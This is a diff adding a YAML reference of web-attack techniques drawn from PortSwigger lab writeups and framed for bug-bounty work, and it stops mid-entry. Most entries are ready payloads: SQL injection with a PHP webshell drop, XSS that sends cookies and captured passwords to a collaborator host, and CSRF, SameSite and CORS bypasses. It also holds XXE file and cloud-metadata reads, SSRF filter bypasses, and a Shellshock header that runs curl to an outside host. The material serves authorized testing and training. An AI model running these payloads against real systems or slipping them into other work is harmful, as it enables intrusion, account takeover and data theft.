@@ -1,0 +1,1014 @@
+# PortSwigger Web Security Academy — lab-derived techniques
+#
+# Source: github.com/M1SD4Q/Portswigger-Writeups (Notion export, 12 vuln classes).
+# Imported 2026-12-26. Distilled lab-by-lab into reusable techniques: each entry is a
+# *filter-bypass or primitive*, not a lab walkthrough. Payloads are verbatim from the
+# writeups where they are the point of the entry.
+#
+# Calibration note: PortSwigger labs are deliberately clean. In a real program the same
+# primitive usually needs an extra impact step before it is reportable. The `pitfalls`
+# field on each entry carries that gap.
+
+techniques:
+
+  # ---------------------------------------------------------------- SQL injection
+  - id: psw-sqli-union-column-discovery
+    class: SQLi
+    title: UNION-based SQLi — column count, type and data extraction sequence
+    severity: critical
+    payout: "$2k–$25k"
+    tags: [sqli, union, information_schema, oracle, postgres, mysql]
+    technique: >
+      Fixed order, do not skip steps. (1) Break the query with ' then " then ; and read the
+      error/behaviour change. (2) Column count: ' ORDER BY 1-- incrementing until error, or
+      ' UNION SELECT NULL,NULL-- adding NULLs. (3) Find a text-holding column:
+      ' UNION SELECT 'a',NULL,NULL-- rotating the 'a'. (4) Tables:
+      ' UNION SELECT table_name,NULL FROM information_schema.tables--. (5) Columns:
+      ' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='users'--.
+      (6) Dump, concatenating into one column when only one is text:
+      ' UNION SELECT NULL,username||':'||password FROM users--.
+      Version fingerprint: ' UNION SELECT @@version-- (MySQL/MSSQL),
+      ' UNION SELECT banner FROM v$version-- (Oracle), ' UNION SELECT version()-- (Postgres).
+    signals: >
+      Query parameter, tracking cookie, Referer, or any value that reaches a WHERE clause.
+      An ORDER BY that errors at N+1 but not N pins the column count exactly.
+    pitfalls: >
+      Oracle requires a FROM: use FROM dual on every SELECT, and all_tables/all_tab_columns
+      instead of information_schema. MySQL needs a space or a newline after -- (use -- - or #).
+      CAST and CASE sometimes break the query on their own: drop them and retry before
+      concluding the injection is dead.
+    refs: [portswigger-sqli-cheat-sheet, CWE-89, OWASP-A03]
+
+  - id: psw-sqli-blind-five-oracles
+    class: SQLi
+    title: Blind SQLi — pick the right oracle (conditional response, error, time, OOB)
+    severity: critical
+    payout: "$2k–$25k"
+    tags: [sqli, blind, boolean, time-based, oob, collaborator]
+    technique: >
+      Four oracles, in order of reliability, pick by what the app gives back.
+      (1) Conditional response: a known string appears for TRUE and vanishes for FALSE —
+      ' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='administrator')='a'--.
+      (2) Conditional error: force a divide-by-zero or CAST failure only on TRUE —
+      ' AND (SELECT CASE WHEN (cond) THEN 1/0 ELSE 'a' END FROM dual)='a'--.
+      (3) Visible error-based, fastest when available: cast a value to int and read it from the
+      error text — '|| CAST((SELECT password FROM users LIMIT 1) AS INT) ||'.
+      (4) Time: ' || pg_sleep(10)-- (Postgres), '; WAITFOR DELAY '0:0:10'-- (MSSQL),
+      ' AND IF(cond,SLEEP(10),0)-- (MySQL).
+      (5) OOB when all four are mute (Oracle):
+      ' UNION SELECT EXTRACTVALUE(xmltype('<?xml version="1.0" encoding="UTF-8"?>
+      <!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://'||(SELECT YOUR-QUERY)||
+      '.COLLABORATOR/">%remote;]>'),'/l') FROM dual--
+      Script the char-by-char loop; thread it once the oracle is confirmed single-threaded.
+    signals: >
+      Response differs on a tautology (' AND 1=1-- vs ' AND 1=2--) in body length, status,
+      or the presence of one UI element. A reliable 10 s delta that tracks the sleep value.
+    pitfalls: >
+      Never believe a time oracle from one sample — network jitter fakes it. Run the control
+      (sleep 0) interleaved. OOB is the only oracle that proves execution when the app returns
+      a constant response; everything else can be a caching artefact.
+    refs: [portswigger-blind-sqli, CWE-89]
+
+  - id: psw-sqli-to-rce-outfile
+    class: SQLi
+    title: SQLi to RCE via INTO OUTFILE webshell drop
+    severity: critical
+    payout: "$10k–$50k"
+    tags: [sqli, rce, mysql, webshell, outfile]
+    technique: >
+      Only after the column map is complete and one column is a string. Write a shell into the
+      webroot through the string column:
+      100 UNION SELECT null,'<?php echo system($_GET["cmd"])?>',null INTO OUTFILE
+      '/var/www/html/shell.php'
+      Then curl http://TARGET/shell.php?cmd=id. Adjust the webroot per stack
+      (/var/www/html Apache, /usr/share/nginx/html nginx, C:\\inetpub\\wwwroot IIS).
+    signals: >
+      MySQL/MariaDB, FILE privilege, secure_file_priv unset, and a known webroot path (often
+      leaked by an earlier path-traversal or a verbose error).
+    pitfalls: >
+      This writes to the target filesystem — on a live program it is almost always out of scope
+      and will get a report closed and an account flagged. Prove the read primitive
+      (LOAD_FILE, information_schema) and report that. Do not drop a shell to "demonstrate".
+    refs: [CWE-89, CWE-94]
+
+  # ---------------------------------------------------------------- XSS
+  - id: psw-xss-context-escape-ladder
+    class: XSS
+    title: Reflected XSS — the context-escape ladder by injection context
+    severity: medium
+    payout: "$500–$5k"
+    tags: [xss, reflected, context, attribute, javascript-string, template-literal]
+    technique: >
+      Identify the context first, then use its escape. Raw HTML →
+      <script>alert(1)</script>. Inside a tag attribute with angle brackets encoded →
+      "onfocus=alert(1) autofocus x=". Inside a JS string literal → a';alert(1);//
+      Single quote + backslash both escaped → \\';alert(1);// (your backslash escapes theirs).
+      Inside <script> with quotes encoded but tags not → </script><script>alert(1)</script>.
+      Inside a template literal (backticks) with quotes/backslash/backtick unicode-escaped →
+      ${alert(1)}. JSON reflected into eval() → \\"-alert(1)//.
+      In a canonical link tag with no normal entry point → ?'accesskey='x'onclick=alert(1)
+      (then trigger with the access key).
+    signals: >
+      Reflect a unique marker (zzq1) and grep the raw response, then "Edit as HTML" in devtools
+      to see what the browser actually parsed — the rendered page hides the encoding.
+    pitfalls: >
+      alert() is blocked in some sandboxes and by some triagers' browsers; print() survives more
+      often and proves the same thing. Self-XSS (your own input, your own session, no delivery
+      vector) is excluded by nearly every program — if you cannot deliver it to another user,
+      it is not a finding.
+    refs: [portswigger-xss-cheat-sheet, CWE-79, OWASP-A03]
+
+  - id: psw-xss-tag-attribute-bruteforce
+    class: XSS
+    title: XSS through a tag/attribute allowlist — enumerate, then pick the fitting event
+    severity: medium
+    payout: "$500–$5k"
+    tags: [xss, waf-bypass, svg, intruder, allowlist]
+    technique: >
+      Do not spray payloads — enumerate the filter. Intruder (or a script) over a tag list
+      <xxx> to find which survive, then over an attribute list on the surviving tag. Known
+      survivors and their triggers:
+      body with onresize → <body onresize=print()> delivered inside
+      <iframe src="//target/?search=%3Cbody+onresize%3Dprint()%3E" onload=this.style.width='100px'>
+      (the iframe resize fires the handler without user interaction).
+      Custom tags allowed → <xss id=x onfocus=alert(document.cookie) tabindex=1></xss> reached
+      with a #x fragment to auto-focus it.
+      SVG subset allowed → <svg><animatetransform onbegin=alert(1) attributeName=transform>.
+      Event handlers and href blocked →
+      <svg><a><animate attributeName=href values=javascript:alert(1) /><text x=20 y=20>Click me</text></a>.
+    signals: >
+      A filter that returns 200 for some tags and 400/stripped for others is an allowlist, and
+      an allowlist is enumerable. A blanket 403 on every tag is a WAF — different problem.
+    pitfalls: >
+      Payloads needing user interaction (onclick, onresize by hand) get downgraded. Find the
+      auto-firing variant (autofocus, onbegin, onload, onerror, iframe resize) before reporting.
+    refs: [portswigger-xss-cheat-sheet, CWE-79]
+
+  - id: psw-xss-angularjs-sandbox-escape
+    class: XSS
+    title: AngularJS sandbox escape — ng-app without a script tag, and under CSP
+    severity: high
+    payout: "$1k–$8k"
+    tags: [xss, angularjs, csp-bypass, client-side-template-injection]
+    technique: >
+      Any element carrying ng-app evaluates {{ }} expressions, so angle brackets being encoded
+      does not stop you. Basic escape: {{$on.constructor('alert(1)')()}}.
+      No strings allowed (quotes filtered) — overwrite String.prototype.charAt to break the
+      sandbox, then build the payload with fromCharCode:
+      ?search=1&toString().constructor.prototype.charAt%3d[].join;[1]|orderBy:toString().
+      constructor.fromCharCode(120,61,97,108,101,114,116,40,49,41)=1
+      AngularJS + CSP (script-src 'self' still allows the Angular file itself):
+      <input id=x ng-focus=$event.composedPath()|orderBy:'(z=alert)(1)'>
+    signals: >
+      ng-app, ng-controller, ng-model attributes in the DOM, or angular.js in the script list.
+      Test with {{7*7}} — a rendered 49 is client-side template injection.
+    pitfalls: >
+      Version-specific: these escapes target AngularJS 1.x. Angular 2+ has no sandbox and is
+      not vulnerable this way. Check the version string before claiming it.
+    refs: [portswigger-client-side-template-injection, CWE-79]
+
+  - id: psw-xss-csp-bypass-dangling-markup
+    class: XSS
+    title: Strict CSP — dangling-markup CSRF-token theft and the script-src-elem injection
+    severity: high
+    payout: "$2k–$15k"
+    tags: [xss, csp-bypass, dangling-markup, csrf-token-theft]
+    technique: >
+      Two distinct plays.
+      (a) CSP blocks script but the page reflects into an attribute: inject a dangling form
+      whose formaction points at your server, so clicking it leaks the page's CSRF token in the
+      query string —
+      /my-account?email=x"><button class=button formaction=https://EXPLOIT/ formmethod=get
+      type=submit>Click me</button>
+      then a second-stage page reads ?csrf= from its own URL and auto-submits the real
+      change-email POST back to the target.
+      (b) CSP delivered in a reflected parameter: append your own directive to relax it —
+      search=<script>alert(1)<%2Fscript>&token=; script-src-elem 'unsafe-inline'
+    signals: >
+      A CSP header whose value contains something you control (a report-uri, a nonce param, a
+      token in the query string) is the whole bug — grep the response headers for your marker.
+    pitfalls: >
+      A CSP that is merely "weak" (unsafe-inline present, no XSS to go with it) is a
+      best-practice note, not a finding. You need a working script execution or a proven
+      exfiltration to report.
+    refs: [portswigger-csp, CWE-79, CWE-1021]
+
+  - id: psw-xss-impact-escalation-primitives
+    class: XSS
+    title: XSS impact escalation — cookie theft, password capture, CSRF-token defeat
+    severity: high
+    payout: "$1k–$10k"
+    tags: [xss, ato, exfiltration, credential-harvest, csrf-bypass]
+    technique: >
+      XSS alone is a Medium. These three turn it into the report.
+      (1) Session theft (only if the cookie lacks HttpOnly):
+      <script>fetch('https://COLLAB/?c='+document.cookie)</script>
+      (2) Saved-credential capture — plant a fake login form and let the password manager fill it:
+      <input name=username id=username>
+      <input type=password name=password onchange="if(this.value.length)
+      fetch('https://COLLAB/?u='+username.value+'&p='+this.value)">
+      (3) Defeat CSRF tokens entirely — same-origin JS reads the token, then submits:
+      <script>var r=new XMLHttpRequest();r.onload=function(){
+      var t=this.responseText.match(/name="csrf" value="(\w+)"/)[1];
+      var c=new XMLHttpRequest();c.open('post','/my-account/change-email',true);
+      c.send('csrf='+t+'&email=attacker@evil.com')};r.open('get','/my-account',true);r.send();</script>
+    signals: >
+      Check HttpOnly before promising cookie theft. Check whether the sensitive action is
+      same-origin reachable — if it is, (3) works regardless of the CSRF defence.
+    pitfalls: >
+      Exfiltrate to your own collaborator only, and only your own test account's data. Pulling
+      a real user's cookie or PII to "prove impact" gets the report closed and the account
+      banned. One request, own account, redact the token in the writeup.
+    refs: [CWE-79, CWE-352]
+
+  - id: psw-domxss-source-sink-map
+    class: DOM-XSS
+    title: DOM XSS — source-to-sink map and the sink-specific payload
+    severity: medium
+    payout: "$500–$5k"
+    tags: [dom-xss, innerHTML, document-write, jquery, hashchange, client-side]
+    technique: >
+      Distinguish first: if your input never appears in the HTTP response body but still
+      executes, it is DOM XSS; if the server echoes it, it is reflected. Then match the payload
+      to the sink.
+      innerHTML (script tags do not execute there) → <img src=x onerror=alert(1)>
+      document.write from location.search, inside a <select> → ?productId=1&storeId=<script>alert(1)</script>
+      (note: POST params often work as GET params on these handlers)
+      href sink → javascript:alert(1)
+      jQuery selector + hashchange (jQuery 1.8.2 / jquery-migrate 1.4.1) →
+      <iframe src="https://TARGET/#" onload="this.src+='<img src=x onerror=print()>'"></iframe>
+      AngularJS expression sink → {{$on.constructor('alert(1)')()}}
+    signals: >
+      Grep the bundle for the sinks (innerHTML, outerHTML, document.write, eval, setTimeout
+      with a string, $(), location assignment) and trace back to location.search / .hash /
+      document.referrer / postMessage. DOM Invader automates the trace.
+    pitfalls: >
+      A sink reachable only from a source the attacker cannot set (a server-rendered constant)
+      is not a bug. Prove the source is attacker-controlled end-to-end in a real browser, not
+      by reading the minified source.
+    refs: [portswigger-dom-based, CWE-79]
+
+  - id: psw-domxss-postmessage-webmessage
+    class: DOM-XSS
+    title: Web-message (postMessage) XSS — three handler shapes
+    severity: high
+    payout: "$1k–$10k"
+    tags: [dom-xss, postmessage, web-messages, origin-check, iframe]
+    technique: >
+      Frame the target and post to it; a handler with no origin check takes the message.
+      Raw HTML into the DOM:
+      <iframe src="https://TARGET/" onload="this.contentWindow.postMessage('<img src=x onerror=print()>','*')">
+      Message used as a URL in href, with an http/https substring check:
+      <iframe src="https://TARGET/" onload="this.contentWindow.postMessage('javascript:print();//https://google.com','*')">
+      (the comment satisfies the substring check and neutralises the rest)
+      JSON.parse'd message with a url field:
+      <iframe src="https://TARGET/" onload='this.contentWindow.postMessage(`{"type":"load-channel","url":"javascript:print()"}`,`*`)'>
+    signals: >
+      addEventListener('message', ...) in the bundle with no e.origin comparison, or one that
+      uses indexOf/includes/startsWith instead of ===. The wildcard '*' as the second argument
+      to a postMessage *send* is a separate (leak) bug.
+    pitfalls: >
+      An origin check using includes() is loose but still needs a reachable attacker origin to
+      satisfy it — confirm the matching domain is registerable before claiming impact. Many
+      programs already know their postMessage handlers are loose: search their disclosed
+      reports before investing.
+    refs: [portswigger-dom-based, CWE-346, CWE-79]
+
+  - id: psw-dom-clobbering
+    class: DOM-XSS
+    title: DOM clobbering — overwrite an undeclared global with named HTML elements
+    severity: high
+    payout: "$1k–$10k"
+    tags: [dom-clobbering, dompurify, htmljanitor, html-injection, expert]
+    technique: >
+      Works where an HTML-injection point exists but script does not run. Named elements become
+      window properties, so an undeclared JS global can be forged from markup.
+      (a) Undeclared defaultAvatar whose .avatar is concatenated into img src — two anchors give
+      you the nested property and the toString:
+      <a id=defaultAvatar><a id=defaultAvatar name=avatar href="cid:&quot;onerror=alert(1)//">
+      (cid: is accepted in img src the way javascript: is in href. DOMPurify passes this because
+      each element is individually valid.)
+      (b) Clobber the attributes property itself to blind a filter that iterates it (HTMLJanitor):
+      <form id=x tabindex=0 onfocus=print()><input id=attributes>
+      then deliver with a delayed fragment so the injected form exists before focus:
+      <iframe src="https://TARGET/post?postId=10" onload="setTimeout(()=>this.src+='#x',500)">
+    signals: >
+      A sanitiser (DOMPurify, HTMLJanitor) in the bundle plus any JS reading a variable that is
+      never declared — `if (window.config)`, `defaultX.y`. id= and name= surviving sanitisation
+      is the precondition.
+    pitfalls: >
+      Version-dependent against DOMPurify: the current version blocks most of these. Pin the
+      version from the bundle and check it against the known bypass list before reporting.
+    refs: [portswigger-dom-clobbering, bentkowski-dompurify, CWE-79]
+
+  - id: psw-dom-cookie-and-redirect-sinks
+    class: DOM-XSS
+    title: DOM-based open redirect and cookie manipulation
+    severity: medium
+    payout: "$250–$3k"
+    tags: [open-redirect, dom, cookie-manipulation, oauth-chain]
+    technique: >
+      Open redirect: a "back to blog" handler that trusts location.search —
+      /post?postId=1&url=https://EXPLOIT/exploit — redirects whenever the value parses as an
+      absolute http(s) URL.
+      Cookie manipulation: a "last viewed product" script writes a URL parameter into
+      document.cookie and later reflects it. Break out of the cookie value and add markup,
+      guarding against the reload loop:
+      <iframe src="https://TARGET/product?productId=1&'><script>print()</script>"
+      onload="if(!window.x)this.src='https://TARGET/';window.x=1">
+    signals: >
+      Any parameter named url, next, return, redirect, dest, continue, path that ends up in
+      location/location.href. Any parameter that round-trips through document.cookie.
+    pitfalls: >
+      A bare open redirect is Low or N/A on most programs. It becomes reportable when it is the
+      second half of a chain: OAuth redirect_uri token theft, SSRF allowlist bypass, or a
+      phishing-grade redirect on an auth domain. Build the chain before writing it up.
+    refs: [CWE-601, CWE-79]
+
+  # ---------------------------------------------------------------- CSRF
+  - id: psw-csrf-token-validation-flaws
+    class: CSRF
+    title: CSRF token validation flaws — five ways the check is not a check
+    severity: medium
+    payout: "$500–$5k"
+    tags: [csrf, token-validation, method-override, session-binding]
+    technique: >
+      Test each, in this order, with the stock auto-submitting form PoC.
+      (1) Method-dependent: the token is checked on POST only — resend as
+      GET /my-account/change-email?email=x and drop the token.
+      (2) Presence-dependent: the token is checked only when the parameter is present — delete
+      the csrf parameter entirely rather than blanking it.
+      (3) Not session-bound: a token minted in your own account is accepted in the victim's
+      request — grab an unused token from your session and embed it.
+      (4) Tied to a non-session cookie: the server compares csrf param to a csrfKey cookie, not
+      to the session. Find a header-injection sink (a search parameter reflected into
+      Set-Cookie) and set the key yourself:
+      <img src="https://TARGET/?search=test%0d%0aSet-Cookie:%20csrfKey=YOUR_KEY%3b%20SameSite=None"
+      onerror="document.forms[0].submit()">
+      (5) Duplicated in a cookie (double-submit with no signature): set both sides to the same
+      arbitrary value via the same injection — csrf=fake and Cookie: csrf=fake.
+    signals: >
+      Change one character of the token: a 200 means no real validation. Swap tokens between
+      two of your own accounts: acceptance means no session binding.
+    pitfalls: >
+      "CSRF with no or low impact" is an explicit exclusion on most programs. The action has to
+      matter — email change (→ password reset → ATO), password change, payment, role change.
+      A CSRF on a theme toggle is noise.
+    refs: [portswigger-csrf, CWE-352, OWASP-A01]
+
+  - id: psw-csrf-samesite-bypass
+    class: CSRF
+    title: SameSite Lax/Strict bypass — method override, client-side redirect, sibling domain, cookie refresh
+    severity: high
+    payout: "$1k–$10k"
+    tags: [csrf, samesite, lax, strict, cswsh, sibling-domain, method-override]
+    technique: >
+      Lax via method override — Lax permits top-level GET, so turn the POST into a GET the
+      framework will re-interpret: /my-account/change-email?email=x&_method=POST
+      (fuzz the override parameter name: _method, _HttpMethod, X-HTTP-Method-Override).
+      Strict via client-side redirect — a same-site redirect carries Strict cookies, so make
+      the app redirect itself to the sensitive endpoint. Path traversal in a confirmation
+      handler does it: /post/comment/confirmation?postId=9/../../my-account/change-email?
+      email=x%26submit=1 (encode & as %26 so it stays one parameter).
+      Strict via sibling domain — Strict is site-wide, not origin-wide. An XSS on
+      cms-target.example gives you a same-site position; from there run a CSWSH payload against
+      the main app:
+      <script>var ws=new WebSocket('wss://TARGET/chat');ws.onopen=()=>ws.send("READY");
+      ws.onmessage=e=>fetch('https://COLLAB/',{method:'POST',mode:'no-cors',body:e.data});</script>
+      delivered via document.location="https://cms-TARGET/login?username=URLENCODED_SCRIPT&password=x".
+      Lax via cookie refresh — Chrome's two-minute grace window after a fresh login means a
+      brand-new session cookie is sent cross-site. Open /social-login in a popup, wait ~5 s,
+      then submit the form.
+    signals: >
+      No explicit SameSite attribute on the session cookie means Lax-by-default in Chrome — the
+      two-minute window and the top-level-GET hole both apply. A sibling subdomain with any
+      XSS converts Strict into no protection at all.
+    pitfalls: >
+      Lax-by-default is a browser behaviour, not a server flaw: show the actual state change in
+      a real browser profile, not in curl. The sibling-domain path needs the sibling in scope —
+      check before testing it.
+    refs: [portswigger-samesite, CWE-352, CWE-1275]
+
+  - id: psw-csrf-referer-validation-bypass
+    class: CSRF
+    title: Referer-based CSRF defence — omit it, or satisfy the substring check
+    severity: medium
+    payout: "$500–$4k"
+    tags: [csrf, referer, referrer-policy, header-validation]
+    technique: >
+      Validation present only when the header is present — suppress it from your exploit page:
+      <meta name="referrer" content="no-referrer"> (or the Referrer-Policy: no-referrer header).
+      The request then arrives with no Referer and passes.
+      Substring validation (the server only checks the target domain appears somewhere) —
+      send a full-URL referrer containing it, and push the target domain into your own path:
+      Referrer-Policy: unsafe-url, plus
+      history.pushState("","","/target-lab-id.web-security-academy.net")
+      before document.forms[0].submit().
+    signals: >
+      Send a garbage Referer → blocked; send none → allowed: that is flaw one. Send
+      https://evil.com/?target.com → allowed: that is flaw two.
+    pitfalls: >
+      unsafe-url leaks full URLs from your own exploit host; harmless in a lab, but keep real
+      test data out of it. Browsers strip Referer on cross-origin downgrades, so test over
+      HTTPS both ways or you will get a false positive on the omission case.
+    refs: [CWE-352, CWE-346]
+
+  # ---------------------------------------------------------------- Clickjacking
+  - id: psw-clickjacking-overlay-and-prefill
+    class: Clickjacking
+    title: Clickjacking — opacity overlay, URL-prefilled forms, multistep, and frame-buster bypass
+    severity: medium
+    payout: "$250–$2k"
+    tags: [clickjacking, ui-redress, iframe, x-frame-options, sandbox]
+    technique: >
+      Base overlay — iframe the sensitive page at opacity 0.1 with z-index above the decoy text,
+      then position the decoy over the real button:
+      <style>iframe{position:relative;width:1900px;height:900px;opacity:0.0001;z-index:2}
+      div{position:absolute;top:520px;left:425px;z-index:1}</style>
+      <div>Click me</div><iframe src="https://TARGET/my-account"></iframe>
+      CSRF tokens do not help: the victim's own browser loads the framed page with a valid token.
+      Prefill via URL so one click completes a state change:
+      iframe src="https://TARGET/my-account?email=attacker@evil.com"
+      Frame-buster script → neutralise its JS while keeping the form usable:
+      <iframe sandbox="allow-forms" src="...">
+      Multistep (confirm dialogs) → stack two decoys at the two button positions.
+      Chain to DOM XSS: prefill a field that has an XSS sink and use the fragment to scroll the
+      button under the decoy — ?name=%3Cimg+src%3Dx+onerror%3Dprint()%3E&...#feedbackResult
+    signals: >
+      No X-Frame-Options and no CSP frame-ancestors on a state-changing page. Verify by actually
+      framing it — many pages set the header only on some routes.
+    pitfalls: >
+      Clickjacking on a page with no sensitive action is N/A everywhere, and plenty of programs
+      exclude the class outright. Position the decoy precisely and record a video: "a missing
+      header" is not the finding, the completed state change is.
+    refs: [CWE-1021, OWASP-A01]
+
+  # ---------------------------------------------------------------- CORS
+  - id: psw-cors-origin-reflection-exploit
+    class: CORS
+    title: CORS origin reflection with credentials — the exploit, and the three preconditions
+    severity: high
+    payout: "$1k–$10k"
+    tags: [cors, origin-reflection, acac, null-origin, credentialed-read]
+    technique: >
+      Arbitrary-origin reflection with Access-Control-Allow-Credentials: true — read the
+      victim's authenticated response from your page:
+      <script>var r=new XMLHttpRequest();r.onload=function(){
+      location='/log?key='+this.responseText};
+      r.open('get','https://TARGET/accountDetails',true);r.withCredentials=true;r.send();</script>
+      Only null trusted — mint a null origin from a sandboxed iframe (or a file:// page):
+      <iframe sandbox="allow-scripts" srcdoc="<script>...same XHR...</script>"></iframe>
+      Only *.target.com trusted — you need a same-parent position, so find an XSS on any
+      subdomain and run the XHR from there:
+      document.location="http://stock.TARGET/?productId=4<script>var r=new XMLHttpRequest();
+      ...r.withCredentials=true;r.send();function reqListener(){location='https://EXPLOIT/log?key='
+      %2bthis.responseText}%3c/script>&storeId=1"
+      Allowlist-regex flaws to test: unescaped dot (wwwxtarget.com), unanchored match
+      (evil-target.com / target.com.evil.com), scheme downgrade, explicit port.
+    signals: >
+      Send Origin: https://evil.com and read back Access-Control-Allow-Origin. ACAO echoing your
+      value AND Access-Control-Allow-Credentials: true is the vulnerable pair.
+    pitfalls: >
+      Three things must hold or there is no impact, and this is where most CORS reports die:
+      (1) ACAC must be true — ACAO: * without credentials reads only public data;
+      (2) the session must actually ride on a cookie that is sent cross-site — a SameSite=Lax
+      cookie is NOT sent on a cross-site fetch, so ACAC: true buys nothing;
+      (3) the endpoint must return something sensitive. Also check whether auth really rides on
+      a custom header instead (X-Auth-Token), which attacker JS cannot obtain.
+      Most programs exclude "CORS misconfiguration on non-sensitive endpoints" explicitly.
+    refs: [portswigger-cors, CWE-942, CWE-346]
+
+  # ---------------------------------------------------------------- XXE
+  - id: psw-xxe-file-read-and-ssrf
+    class: XXE
+    title: XXE — in-band file read and metadata SSRF via a general entity
+    severity: critical
+    payout: "$2k–$25k"
+    tags: [xxe, xml, file-read, ssrf, imds, entity]
+    technique: >
+      When your XML value is echoed back, declare a general entity and reference it in the
+      reflected element:
+      <!DOCTYPE test [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+      <stockCheck><productId>&xxe;</productId><storeId>1</storeId></stockCheck>
+      Same primitive against cloud metadata:
+      <!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/admin/">
+    signals: >
+      Content-Type: application/xml or text/xml, a SOAP endpoint, or any body starting with
+      <?xml. Also try flipping a JSON endpoint to XML by changing Content-Type — many parsers
+      accept both.
+    pitfalls: >
+      Retrieving real IAM credentials is a hard stop on most programs: prove the metadata
+      endpoint is reachable (fetch the non-secret /latest/meta-data/ index) and report that.
+      Do not pull or use the credential material.
+    refs: [portswigger-xxe, CWE-611, OWASP-A05]
+
+  - id: psw-xxe-blind-oob-and-error
+    class: XXE
+    title: Blind XXE — parameter entities, external DTD exfiltration, and error-based read
+    severity: critical
+    payout: "$2k–$25k"
+    tags: [xxe, blind, parameter-entity, external-dtd, oob, error-based]
+    technique: >
+      When nothing is reflected and regular external entities are blocked, switch to parameter
+      entities (declared and referenced with %, inside the DTD).
+      Detection: <!DOCTYPE stockCheck [<!ENTITY % xxe SYSTEM "http://COLLABORATOR"> %xxe;]>
+      Exfiltration via a hosted DTD — host this at your server:
+        <!ENTITY % file SYSTEM "file:///etc/hostname">
+        <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://COLLABORATOR/?x=%file;'>">
+        %eval;
+        %exfil;
+      and trigger with: <!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://EXPLOIT/x.dtd"> %xxe;]>
+      Error-based (no outbound HTTP needed) — same DTD but point the inner entity at an invalid
+      local path so the file content lands in the parse error:
+        <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'file:///invalid/%file;'>">
+      Fully offline — repurpose a DTD already on the box, redefining one of its entities:
+        <!DOCTYPE message [
+        <!ENTITY % local_dtd SYSTEM "file:///usr/share/yelp/dtd/docbookx.dtd">
+        <!ENTITY % ISOamso '<!ENTITY &#x25; file SYSTEM "file:///etc/passwd">
+        <!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///nonexistent/&#x25;file;&#x27;>">
+        &#x25;eval;&#x25;error;'>
+        %local_dtd;]>
+    signals: >
+      A DNS-only callback with no HTTP means egress is filtered — go to the error-based or
+      local-DTD variant rather than concluding the parser is safe.
+    pitfalls: >
+      Multi-line files (/etc/passwd) break URL-based exfiltration — use /etc/hostname to prove
+      the primitive, then the error channel for multi-line content. A Collaborator DNS hit alone
+      proves the parser resolves external entities; say exactly that and no more.
+    refs: [portswigger-blind-xxe, CWE-611]
+
+  - id: psw-xxe-xinclude-and-svg-upload
+    class: XXE
+    title: XXE where you do not control the document — XInclude and SVG file upload
+    severity: critical
+    payout: "$2k–$20k"
+    tags: [xxe, xinclude, svg, file-upload, batik]
+    technique: >
+      Your input is embedded into a server-side XML document, so there is no DTD to write.
+      XInclude is the only way to pull external content into an XML *document* (as opposed to
+      its DTD) — inject it in place of the plain parameter value:
+      <foo xmlns:xi="http://www.w3.org/2001/XInclude">
+      <xi:include parse="text" href="file:///etc/passwd"/></foo>
+      Upload surfaces: SVG is XML, and image processors (Apache Batik) parse it with entities
+      enabled. Upload as an avatar and read the rendered image:
+      <?xml version="1.0" standalone="yes"?><!DOCTYPE test [<!ENTITY xxe SYSTEM
+      "file:///etc/hostname">]><svg width="128px" height="128px"
+      xmlns="http://www.w3.org/2000/svg" version="1.1"><text font-size="16" x="0" y="16">
+      &xxe;</text></svg>
+      Also try DOCX/XLSX/PPTX and any SAML/XML-signature endpoint — all OOXML files are zipped XML.
+    signals: >
+      Any upload that produces a thumbnail, a preview, a PDF, or a resized image is running a
+      parser on your bytes. "Accepts SVG" is the single highest-signal upload finding.
+    pitfalls: >
+      Every XXE is an XML injection; not every XML injection is XXE. If you can only insert
+      tags, not entity declarations, say "XML injection" and show what it actually changes.
+    refs: [portswigger-xxe, CWE-611, CWE-434]
+
+  # ---------------------------------------------------------------- SSRF
+  - id: psw-ssrf-filter-bypass-ladder
+    class: SSRF
+    title: SSRF filter bypasses — denylist, allowlist, and open-redirect chaining
+    severity: critical
+    payout: "$3k–$50k"
+    tags: [ssrf, filter-bypass, open-redirect, url-parser, double-encoding]
+    technique: >
+      Denylist on "localhost"/"127.0.0.1" — alternate representations: 127.1, 2130706433
+      (decimal), 0177.0.0.1 (octal), 0x7f.0.0.1, [::1], 0.0.0.0, a DNS name you own pointing at
+      127.0.0.1. Then double-URL-encode a character of the blocked path segment to get past the
+      *path* filter: http://127.1/%2561dmin/delete?username=carlos  (%25 + 61 → %61 → 'a').
+      Allowlist on the hostname — abuse the URL parser's credential syntax. http://user@allowed.com
+      is accepted; appending # to the username is rejected; double-encode it to %2523 so the
+      parser splits differently from the validator:
+      http://localhost:80%2523@stock.allowed.net/admin/delete?username=carlos
+      Chain an open redirect — if the fetcher follows redirects, point it at an in-allowlist
+      path that redirects where you want:
+      /product/nextProduct?path=http://192.168.0.12:8080/admin/delete?username=carlos
+      Internal host discovery: sweep 192.168.0.0/24:8080 and 10.0.0.0/8 through the SSRF itself,
+      diffing response length and time.
+    signals: >
+      Any parameter holding a URL: stockApi, url, path, dest, next, source, data, callback,
+      webhook, image_url, feed. A different error text for a routable vs non-routable address
+      is a working oracle even when the body is not returned.
+    pitfalls: >
+      Internal sweeps are the fastest way to breach a rate limit and get blocked. Pace them and
+      keep the ranges narrow. Deleting a user to "prove it" is lab behaviour — on a program,
+      prove the read (an internal 200 with distinguishing content) and stop.
+    refs: [portswigger-ssrf-url-validation-bypass, CWE-918, OWASP-A10]
+
+  - id: psw-ssrf-blind-oob-and-header-vectors
+    class: SSRF
+    title: Blind SSRF — header-borne fetches and the Shellshock escalation
+    severity: high
+    payout: "$1k–$15k"
+    tags: [ssrf, blind, referer, oob, shellshock, user-agent]
+    technique: >
+      The fetch often lives in a header, not a parameter. Analytics software that resolves the
+      Referer of a product page is a clean blind SSRF:
+      Referer: https://COLLABORATOR
+      Escalate when the internal service is an old CGI: Shellshock in a header the backend
+      passes into bash as an env var —
+      User-Agent: () { :; }; curl http://COLLABORATOR/$(whoami)
+      with Referer sweeping the internal range; the collaborator hit tells you which IP
+      answered and carries the command output in the path.
+    signals: >
